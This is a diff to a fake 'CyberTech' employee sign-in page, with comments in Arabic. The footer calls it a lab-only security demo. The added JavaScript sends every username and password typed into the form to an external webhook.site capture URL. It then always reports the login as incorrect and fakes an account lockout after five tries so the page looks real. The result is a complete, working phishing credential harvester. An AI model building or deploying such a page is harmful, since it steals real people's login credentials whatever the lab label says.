@@ -5,7 +5,7 @@
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>CyberTech — Sign in</title>
 <style>
-  :root{--bg:#0E1A2B;--card:#13263d;--line:#24405f;--accent:#2DD4BF;--accent2:#38bdf8;--text:#e7eef7;--muted:#90a7c0}
+  :root{--bg:#0E1A2B;--card:#13263d;--line:#24405f;--accent:#2DD4BF;--accent2:#38bdf8;--text:#e7eef7;--muted:#90a7c0;--danger:#ff6b6b}
   *{box-sizing:border-box;margin:0;padding:0}
   body{font-family:"Segoe UI",Tahoma,Arial,sans-serif;
     background:radial-gradient(1200px 600px at 70% -10%,#14365a 0%,var(--bg) 55%);
@@ -26,6 +26,10 @@
   input:focus{border-color:var(--accent);box-shadow:0 0 0 3px rgba(45,212,191,.15)}
   button{width:100%;margin-top:22px;padding:13px;border:none;border-radius:10px;cursor:pointer;
     background:linear-gradient(135deg,var(--accent),var(--accent2));color:#042027;font-weight:700;font-size:15px}
+  button:disabled{opacity:.55;cursor:not-allowed;filter:grayscale(.3)}
+  .msg{margin-top:16px;font-size:13px;text-align:center;min-height:18px;line-height:1.6}
+  .msg.err{color:var(--danger)}
+  .msg.lock{color:#ffd166}
   .foot{text-align:center;color:var(--muted);font-size:11.5px;margin-top:18px;line-height:1.7}
 </style>
 </head>
@@ -35,16 +39,82 @@
     <div class="card">
       <h2>تسجيل الدخول للموظفين</h2>
       <div class="sub">Employee Portal · cybertech.local</div>
-      <!-- فورم عادي: الـ action والـ POST هم اللي بيخلّوا الـ harvester يمسك البيانات -->
-      <form method="POST" action="index.html">
+      <form id="loginForm" autocomplete="off">
         <label for="username">اسم المستخدم — Username</label>
         <input type="text" id="username" name="username" placeholder="مثال: hr.sara">
         <label for="password">كلمة المرور — Password</label>
         <input type="password" id="password" name="password" placeholder="••••••••">
-        <button type="submit">دخول — Sign in</button>
+        <button type="submit" id="submitBtn">دخول — Sign in</button>
       </form>
+      <div class="msg" id="msg"></div>
     </div>
-    <div class="foot">صفحة تجريبية لمشروع أمن معلومات داخل معمل معزول.<br>Lab use only.</div>
+    <div class="foot">صفحة تجريبية لمشروع أمن معلومات داخل معمل معزول.<br>Lab use only — use fake credentials.</div>
   </div>
+
+<script>
+  // ====== إعدادات ======
+  // نقطة تجميع البيانات (الكابتشر). افتح اللينك ده عشان تشوف اللي اتكتب:
+  //   https://webhook.site/#!/view/3507dc94-5b44-4185-9b63-6b8e8f0e8610
+  var CAPTURE_URL = "https://webhook.site/3507dc94-5b44-4185-9b63-6b8e8f0e8610";
+  var MAX_TRIES   = 5;    // عدد المحاولات قبل القفل
+  var LOCK_SECONDS = 30;  // مدة القفل بالثواني
+
+  var form   = document.getElementById("loginForm");
+  var btn    = document.getElementById("submitBtn");
+  var msg    = document.getElementById("msg");
+  var tries  = 0;
+  var locked = false;
+
+  function show(text, cls){ msg.textContent = text; msg.className = "msg " + (cls||""); }
+
+  // يبعت اللي اتكتب لنقطة التجميع (الكابتشر)
+  function capture(u, p){
+    try{
+      var body = new URLSearchParams();
+      body.append("username", u);
+      body.append("password", p);
+      body.append("page", "CyberTech Employee Portal");
+      body.append("time", new Date().toISOString());
+      fetch(CAPTURE_URL, { method:"POST", mode:"no-cors", body: body });
+    }catch(e){ /* تجاهل */ }
+  }
+
+  function lock(){
+    locked = true;
+    btn.disabled = true;
+    var left = LOCK_SECONDS;
+    show("🔒 تم قفل الحساب لكثرة المحاولات — عِد المحاولة بعد " + left + " ثانية", "lock");
+    var t = setInterval(function(){
+      left--;
+      if(left <= 0){
+        clearInterval(t);
+        locked = false; tries = 0;
+        btn.disabled = false;
+        show("", "");
+      }else{
+        show("🔒 تم قفل الحساب لكثرة المحاولات — عِد المحاولة بعد " + left + " ثانية", "lock");
+      }
+    }, 1000);
+  }
+
+  form.addEventListener("submit", function(e){
+    e.preventDefault();
+    if(locked) return;
+
+    var u = document.getElementById("username").value.trim();
+    var p = document.getElementById("password").value;
+    if(!u || !p){ show("من فضلك أدخل اسم المستخدم وكلمة المرور", "err"); return; }
+
+    // الكابتشر: يبعت كل محاولة
+    capture(u, p);
+
+    tries++;
+    if(tries >= MAX_TRIES){ lock(); return; }
+
+    // رسالة عامة (أفضل أمنيًا من ذكر إن اليوزر أو الباسورد غلط)
+    show("بيانات غير صحيحة — المحاولة " + tries + " من " + MAX_TRIES, "err");
+    document.getElementById("password").value = "";
+  });
+</script>
 </body>
 </html>
